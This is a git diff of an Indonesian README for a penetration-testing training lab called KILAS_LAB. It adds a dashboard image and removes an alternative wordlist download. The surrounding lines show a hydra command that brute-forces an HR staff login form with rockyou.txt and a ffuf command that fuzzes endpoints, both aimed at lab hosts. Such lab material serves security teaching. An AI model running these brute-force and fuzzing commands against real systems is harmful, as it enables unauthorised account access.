@@ -36,6 +36,10 @@ Dua kategori materi tersedia:
 - **Kali Linux Tools (5 lab)**, eksploitasi terautomasi dengan `sqlmap`, `ffuf`/`gobuster`, `hydra`, `nikto`/`nuclei`, dan `nmap`.
 - **Manual Web Pentest (10 lab)**, eksploitasi manual: IDOR, business logic, SSRF, JWT, Stored XSS, SSTI, insecure deserialization, command injection, race condition, dan CSRF.
 
+<p align="center">
+  <img src="assets/dashboard_kilas.png" alt="Dashboard KILAS_LAB - katalog lab, progres, dan status target" width="920">
+</p>
+
 ---
 
 ## <img src="https://cdn-icons-png.flaticon.com/128/14/14963.png" width="24" valign="middle" alt="features"> Fitur
@@ -277,11 +281,6 @@ ffuf -u http://<IP-HOST>:8002/FUZZ -w wordlists/endpoints.txt -e .json,.bak,.old
 # Brute-force form HTTP POST portal staf HR dengan rockyou (password ada di
 # belasan percobaan pertama, jadi hydra perlu beberapa puluh attempt)
 hydra -l hr.director -P /usr/share/wordlists/rockyou.txt <IP-HOST> -s 8003 http-post-form \
-  "/login:username=^USER^&password=^PASS^:Login gagal"
-
-# Belum punya rockyou? Pakai wordlist bawaan lab dari target
-curl -O http://<IP-HOST>:8003/wordlists/passwords.txt
-hydra -l hr.director -P passwords.txt <IP-HOST> -s 8003 http-post-form \
   "/login:username=^USER^&password=^PASS^:Login gagal"
 ```
 
